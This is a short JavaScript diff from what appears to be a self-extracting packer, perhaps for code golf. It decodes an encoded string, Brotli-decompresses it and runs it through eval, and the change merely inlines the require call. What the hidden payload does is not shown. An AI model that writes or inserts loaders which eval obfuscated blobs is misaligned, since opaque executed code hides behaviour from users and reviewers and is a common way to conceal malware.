@@ -2,5 +2,4 @@ K=96,s=`i#aàgp}ZsLOMM-=RH3=|PBvHg7||cg=?	w2TP7TOy=2TfPnN%z6xwW
 b=[]
 v=n=0
 for(c of s)v=v<<7|c.charCodeAt()%128^K,(n+=7)>7&&b.push(v>>(n-=8)&255)
-B=require('zlib')
-eval(B.brotliDecompressSync(Buffer.from(b))+'')
+eval(require('zlib').brotliDecompressSync(Buffer.from(b))+'')
